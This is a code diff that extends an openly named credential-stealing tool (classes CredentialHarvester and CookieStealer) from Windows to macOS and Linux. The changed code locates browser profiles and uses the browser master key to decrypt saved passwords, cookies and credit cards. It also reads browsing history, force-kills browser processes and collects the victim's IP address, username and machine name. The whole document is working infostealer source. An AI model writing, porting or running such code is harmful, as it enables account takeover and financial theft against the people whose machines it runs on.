@@ -528,45 +528,78 @@ class CredentialHarvester:
             import base64
             import shutil
             import requests
-            from Crypto.Cipher import AES
-            import win32crypt
             import zipfile
             import io
             import time
             import random
             from typing import Union
-            from win32crypt import CryptUnprotectData
+            try:
+                import win32crypt
+                from win32crypt import CryptUnprotectData
+            except ImportError:
+                win32crypt = None
+                CryptUnprotectData = None
 
             class Browsers:
                 def __init__(self):
-                    self.appdata = os.getenv('LOCALAPPDATA')
-                    self.roaming = os.getenv('APPDATA')
-                    self.browsers = {{
-                        'kometa': self.appdata + '\\Kometa\\User Data',
-                        'orbitum': self.appdata + '\\Orbitum\\User Data',
-                        'cent-browser': self.appdata + '\\CentBrowser\\User Data',
-                        '7star': self.appdata + '\\7Star\\7Star\\User Data',
-                        'sputnik': self.appdata + '\\Sputnik\\Sputnik\\User Data',
-                        'vivaldi': self.appdata + '\\Vivaldi\\User Data',
-                        'google-chrome-sxs': self.appdata + '\\Google\\Chrome SxS\\User Data',
-                        'google-chrome': self.appdata + '\\Google\\Chrome\\User Data',
-                        'epic-privacy-browser': self.appdata + '\\Epic Privacy Browser\\User Data',
-                        'microsoft-edge': self.appdata + '\\Microsoft\\Edge\\User Data',
-                        'uran': self.appdata + '\\uCozMedia\\Uran\\User Data',
-                        'yandex': self.appdata + '\\Yandex\\YandexBrowser\\User Data',
-                        'brave': self.appdata + '\\BraveSoftware\\Brave-Browser\\User Data',
-                        'iridium': self.appdata + '\\Iridium\\User Data',
-                        'opera': self.roaming + '\\Opera Software\\Opera Stable',
-                        'opera-gx': self.roaming + '\\Opera Software\\Opera GX Stable',
-                        'coc-coc': self.appdata + '\\CocCoc\\Browser\\User Data',
-                        'firefox': 'firefox'  # Special marker - handled separately
-                    }}
-                    
-                    # Firefox profile directories (checked separately)
-                    self.firefox_profile_dirs = [
-                        os.path.join(self.roaming, 'Mozilla', 'Firefox', 'Profiles'),
-                        os.path.join(self.appdata, 'Mozilla', 'Firefox', 'Profiles')
-                    ]
+                    home_dir = os.path.expanduser('~')
+                    self.appdata = os.getenv('LOCALAPPDATA') or os.path.join(home_dir, 'AppData', 'Local')
+                    self.roaming = os.getenv('APPDATA') or os.path.join(home_dir, 'AppData', 'Roaming')
+                    if platform.system() == 'Darwin':
+                        app_sup = os.path.join(home_dir, 'Library', 'Application Support')
+                        self.browsers = {{
+                            'google-chrome': os.path.join(app_sup, 'Google', 'Chrome'),
+                            'microsoft-edge': os.path.join(app_sup, 'Microsoft Edge'),
+                            'brave': os.path.join(app_sup, 'BraveSoftware', 'Brave-Browser'),
+                            'vivaldi': os.path.join(app_sup, 'Vivaldi'),
+                            'opera': os.path.join(app_sup, 'com.operasoftware.Opera'),
+                            'firefox': 'firefox'
+                        }}
+                        self.firefox_profile_dirs = [
+                            os.path.join(app_sup, 'Firefox', 'Profiles'),
+                        ]
+                    elif platform.system() == 'Linux':
+                        cfg_dir = os.path.join(home_dir, '.config')
+                        self.browsers = {{
+                            'google-chrome': os.path.join(cfg_dir, 'google-chrome'),
+                            'chromium': os.path.join(cfg_dir, 'chromium'),
+                            'microsoft-edge': os.path.join(cfg_dir, 'microsoft-edge'),
+                            'brave': os.path.join(cfg_dir, 'BraveSoftware', 'Brave-Browser'),
+                            'vivaldi': os.path.join(cfg_dir, 'vivaldi'),
+                            'opera': os.path.join(cfg_dir, 'opera'),
+                            'firefox': 'firefox'
+                        }}
+                        self.firefox_profile_dirs = [
+                            os.path.join(home_dir, '.mozilla', 'firefox'),
+                            os.path.join(home_dir, 'snap', 'firefox', 'common', '.mozilla', 'firefox'),
+                        ]
+                    else:
+                        self.browsers = {{
+                            'kometa': self.appdata + '\\Kometa\\User Data',
+                            'orbitum': self.appdata + '\\Orbitum\\User Data',
+                            'cent-browser': self.appdata + '\\CentBrowser\\User Data',
+                            '7star': self.appdata + '\\7Star\\7Star\\User Data',
+                            'sputnik': self.appdata + '\\Sputnik\\Sputnik\\User Data',
+                            'vivaldi': self.appdata + '\\Vivaldi\\User Data',
+                            'google-chrome-sxs': self.appdata + '\\Google\\Chrome SxS\\User Data',
+                            'google-chrome': self.appdata + '\\Google\\Chrome\\User Data',
+                            'epic-privacy-browser': self.appdata + '\\Epic Privacy Browser\\User Data',
+                            'microsoft-edge': self.appdata + '\\Microsoft\\Edge\\User Data',
+                            'uran': self.appdata + '\\uCozMedia\\Uran\\User Data',
+                            'yandex': self.appdata + '\\Yandex\\YandexBrowser\\User Data',
+                            'brave': self.appdata + '\\BraveSoftware\\Brave-Browser\\User Data',
+                            'iridium': self.appdata + '\\Iridium\\User Data',
+                            'opera': self.roaming + '\\Opera Software\\Opera Stable',
+                            'opera-gx': self.roaming + '\\Opera Software\\Opera GX Stable',
+                            'coc-coc': self.appdata + '\\CocCoc\\Browser\\User Data',
+                            'firefox': 'firefox'  # Special marker - handled separately
+                        }}
+                        
+                        # Firefox profile directories (checked separately)
+                        self.firefox_profile_dirs = [
+                            os.path.join(self.roaming, 'Mozilla', 'Firefox', 'Profiles'),
+                            os.path.join(self.appdata, 'Mozilla', 'Firefox', 'Profiles')
+                        ]
 
                     self.profiles = [
                         'Default',
@@ -602,33 +635,32 @@ class CredentialHarvester:
                         print(f"Processing browser: {{name}} at {{path}}")
                         
                         # FIXED: Get master key for this browser (may differ per profile in some cases)
-                        master_key = self.get_master_key(path + '\\Local State')
-                        if not master_key:
-                            print(f"Could not get master key for {{name}}")
-                            continue
+                        master_key = self.get_master_key(os.path.join(path, 'Local State'))
 
                         for profile in self.profiles:
                             # FIXED: Copy database files to temp location before reading to avoid locking
                             # Process each data type sequentially
-                            try:
-                                self._process_passwords(name, path, profile, master_key)
-                            except Exception as e:
-                                print(f"Error processing passwords for {{name}} {{profile}}: {{e}}")
-                            
-                            try:
-                                self._process_cookies(name, path, profile, master_key)
-                            except Exception as e:
-                                print(f"Error processing cookies for {{name}} {{profile}}: {{e}}")
-                            
+                            if master_key:
+                                try:
+                                    self._process_passwords(name, path, profile, master_key)
+                                except Exception as e:
+                                    print(f"Error processing passwords for {{name}} {{profile}}: {{e}}")
+                                
+                                try:
+                                    self._process_cookies(name, path, profile, master_key)
+                                except Exception as e:
+                                    print(f"Error processing cookies for {{name}} {{profile}}: {{e}}")
+
                             try:
                                 self._process_history(name, path, profile)
                             except Exception as e:
                                 print(f"Error processing history for {{name}} {{profile}}: {{e}}")
                             
-                            try:
-                                self._process_credit_cards(name, path, profile, master_key)
-                            except Exception as e:
-                                print(f"Error processing credit cards for {{name}} {{profile}}: {{e}}")
+                            if master_key:
+                                try:
+                                    self._process_credit_cards(name, path, profile, master_key)
+                                except Exception as e:
+                                    print(f"Error processing credit cards for {{name}} {{profile}}: {{e}}")
 
                     print(f"Browser data collection complete. Credentials: {{len(self.credentials_data)}}, History: {{len(self.history_data)}}")
 
@@ -678,9 +710,9 @@ class CredentialHarvester:
                 def _process_passwords(self, name: str, path: str, profile: str, master_key: bytes):
                     """Process passwords - FIXED: copy to temp before reading"""
                     if name == 'opera' or name == 'opera-gx':
-                        db_path = path + '\\Login Data'
+                        db_path = os.path.join(path, 'Login Data')
                     else:
-                        db_path = path + '\\' + profile + '\\Login Data'
+                        db_path = os.path.join(path, profile, 'Login Data')
                     
                     # Copy to temp to avoid locking
                     temp_db = self._copy_db_to_temp(db_path)
@@ -717,9 +749,13 @@ class CredentialHarvester:
                 def _process_cookies(self, name: str, path: str, profile: str, master_key: bytes):
                     """Process cookies - FIXED: copy to temp before reading"""
                     if name == 'opera' or name == 'opera-gx':
-                        db_path = path + '\\Network\\Cookies'
+                        db_path = os.path.join(path, 'Network', 'Cookies')
+                        if not os.path.exists(db_path):
+                            db_path = os.path.join(path, 'Cookies')
                     else:
-                        db_path = path + '\\' + profile + '\\Network\\Cookies'
+                        db_path = os.path.join(path, profile, 'Network', 'Cookies')
+                        if not os.path.exists(db_path):
+                            db_path = os.path.join(path, profile, 'Cookies')
                     
                     # Copy to temp to avoid locking
                     temp_db = self._copy_db_to_temp(db_path)
@@ -750,9 +786,9 @@ class CredentialHarvester:
                 def _process_history(self, name: str, path: str, profile: str):
                     """Process history - already had temp file copy, kept that approach"""
                     if name == 'opera' or name == 'opera-gx':
-                        db_path = path + '\\History'
+                        db_path = os.path.join(path, 'History')
                     else:
-                        db_path = path + '\\' + profile + '\\History'
+                        db_path = os.path.join(path, profile, 'History')
                     
                     # Copy to temp to avoid locking
                     temp_db = self._copy_db_to_temp(db_path)
@@ -790,9 +826,9 @@ class CredentialHarvester:
                 def _process_credit_cards(self, name: str, path: str, profile: str, master_key: bytes):
                     """Process credit cards - FIXED: copy to temp before reading"""
                     if name in ['opera', 'opera-gx']:
-                        db_path = path + '\\Web Data'
+                        db_path = os.path.join(path, 'Web Data')
                     else:
-                        db_path = path + '\\' + profile + '\\Web Data'
+                        db_path = os.path.join(path, profile, 'Web Data')
                     
                     # Copy to temp to avoid locking
                     temp_db = self._copy_db_to_temp(db_path)
@@ -1056,21 +1092,46 @@ class CookieStealer:
         self.unique_domains = set()
         self.used_junction_names = set()
         
-        # Browser configurations
-        self.CHROME_PATH = rf"C:\Program Files\Google\Chrome\Application\chrome.exe"
-        self.CHROME_USER_DATA_DIR = os.path.join(os.getenv('LOCALAPPDATA'), 'Google', 'Chrome', 'User Data')
-        self.CHROME_COOKIE_FILE = os.path.join(os.getenv('TEMP'), 'chrome_cookies.json')
+        # Browser configurations (cross-platform: Windows, macOS, Linux)
+        home_dir = os.path.expanduser('~')
+        temp_base = os.getenv('TEMP') or tempfile.gettempdir()
+        sys_name = platform.system()
 
-        self.EDGE_PATH = rf"C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe"
-        self.EDGE_USER_DATA_DIR = os.path.join(os.getenv('LOCALAPPDATA'), 'Microsoft', 'Edge', 'User Data')
-        self.EDGE_COOKIE_FILE = os.path.join(os.getenv('TEMP'), 'edge_cookies.json')
+        if sys_name == 'Windows':
+            local_appdata = os.getenv('LOCALAPPDATA') or os.path.join(home_dir, 'AppData', 'Local')
+            roaming_appdata = os.getenv('APPDATA') or os.path.join(home_dir, 'AppData', 'Roaming')
+            self.CHROME_PATH = r"C:\Program Files\Google\Chrome\Application\chrome.exe"
+            self.CHROME_USER_DATA_DIR = os.path.join(local_appdata, 'Google', 'Chrome', 'User Data')
+            self.EDGE_PATH = r"C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe"
+            self.EDGE_USER_DATA_DIR = os.path.join(local_appdata, 'Microsoft', 'Edge', 'User Data')
+            self.FIREFOX_PROFILE_DIRS = [
+                os.path.join(roaming_appdata, 'Mozilla', 'Firefox', 'Profiles'),
+                os.path.join(local_appdata, 'Mozilla', 'Firefox', 'Profiles'),
+                os.path.join(local_appdata, 'Packages', 'Mozilla.Firefox_*', 'LocalCache', 'Roaming', 'Mozilla', 'Firefox', 'Profiles')
+            ]
+        elif sys_name == 'Darwin':
+            app_support = os.path.join(home_dir, 'Library', 'Application Support')
+            self.CHROME_PATH = "/Applications/Google Chrome.app/Contents/MacOS/Google Chrome"
+            self.CHROME_USER_DATA_DIR = os.path.join(app_support, 'Google', 'Chrome')
+            self.EDGE_PATH = "/Applications/Microsoft Edge.app/Contents/MacOS/Microsoft Edge"
+            self.EDGE_USER_DATA_DIR = os.path.join(app_support, 'Microsoft Edge')
+            self.FIREFOX_PROFILE_DIRS = [
+                os.path.join(app_support, 'Firefox', 'Profiles'),
+            ]
+        else:
+            config_dir = os.path.join(home_dir, '.config')
+            self.CHROME_PATH = "google-chrome"
+            self.CHROME_USER_DATA_DIR = os.path.join(config_dir, 'google-chrome')
+            self.EDGE_PATH = "microsoft-edge"
+            self.EDGE_USER_DATA_DIR = os.path.join(config_dir, 'microsoft-edge')
+            self.FIREFOX_PROFILE_DIRS = [
+                os.path.join(home_dir, '.mozilla', 'firefox'),
+                os.path.join(home_dir, 'snap', 'firefox', 'common', '.mozilla', 'firefox'),
+            ]
 
-        self.FIREFOX_PROFILE_DIRS = [
-            os.path.join(os.getenv('APPDATA'), 'Mozilla', 'Firefox', 'Profiles'),
-            os.path.join(os.getenv('LOCALAPPDATA'), 'Mozilla', 'Firefox', 'Profiles'),
-            os.path.join(os.getenv('LOCALAPPDATA'), 'Packages', 'Mozilla.Firefox_*', 'LocalCache', 'Roaming', 'Mozilla', 'Firefox', 'Profiles')
-        ]
-        self.FIREFOX_COOKIE_FILE = os.path.join(os.getenv('TEMP'), 'firefox_cookies.json')
+        self.CHROME_COOKIE_FILE = os.path.join(temp_base, 'chrome_cookies.json')
+        self.EDGE_COOKIE_FILE = os.path.join(temp_base, 'edge_cookies.json')
+        self.FIREFOX_COOKIE_FILE = os.path.join(temp_base, 'firefox_cookies.json')
 
     def steal_cookies(self):
         """Main method to steal cookies from all browsers and all profiles"""
@@ -1258,7 +1319,7 @@ class CookieStealer:
 
     def _extract_chromium_cookies(self, cookie_db_path, master_key):
         """Extract and decrypt cookies from Chromium SQLite database"""
-        temp_dir = os.getenv('TEMP')
+        temp_dir = os.getenv('TEMP') or tempfile.gettempdir()
         db_name = f"cr_sq_{{os.path.basename(os.path.dirname(os.path.dirname(cookie_db_path)))}}.db"
         temp_db = os.path.join(temp_dir, db_name)
         
@@ -1491,11 +1552,10 @@ class CookieStealer:
     def _kill_browser(self, process_name):
         """Kill browser processes and all children aggressively"""
         try:
-            # Kill by image name, forcing all instances and sub-processes to close
-            subprocess.run(f'taskkill /F /T /IM {{process_name}}', shell=True,
-                         stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
-            # Short sleep to allow OS to release file handles
-            time.sleep(2)
+            if platform.system() == 'Windows':
+                subprocess.run(f'taskkill /F /T /IM {{process_name}}', shell=True,
+                             stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+                time.sleep(2)
         except:
             pass
 
@@ -1542,7 +1602,7 @@ class CookieStealer:
 
     def _extract_firefox_cookies(self, profile_dir):
         """Extract cookies from Firefox SQLite database with WAL and table verification"""
-        temp_dir = os.getenv('TEMP')
+        temp_dir = os.getenv('TEMP') or tempfile.gettempdir()
         base_name = os.path.basename(profile_dir)
         temp_db = os.path.join(temp_dir, f"ff_sq_{{base_name}}.sqlite")
         temp_wal = os.path.join(temp_dir, f"ff_sq_{{base_name}}.sqlite-wal")
@@ -1666,9 +1726,9 @@ class CookieStealer:
             return {{
                 'ip_address': ip_address,
                 'location': location,
-                'username': os.getenv('USERNAME') or os.getlogin(),
+                'username': _get_safe_username(),
                 'computer_name': os.getenv('COMPUTERNAME') or platform.node(),
-                'windows_version': platform.version(),
+                'windows_version': platform.platform(),
                 'user_agent': self.config.USER_AGENT if hasattr(self, 'config') else 'Unknown'
             }}
         except Exception as e:
@@ -1708,7 +1768,7 @@ class CookieStealer:
                 system_info['user_agent'] = browser_user_agent
 
             # Create temporary file with random folder name
-            temp_dir = os.path.join(os.getenv('TEMP'), 'cookie_stealer_' + str(random.randint(1000,9999)))
+            temp_dir = os.path.join(os.getenv('TEMP') or tempfile.gettempdir(), 'cookie_stealer_' + str(random.randint(1000,9999)))
             os.makedirs(temp_dir, exist_ok=True)
 
             temp_file = os.path.join(temp_dir, f'{{browser_name}}_cookies.json')
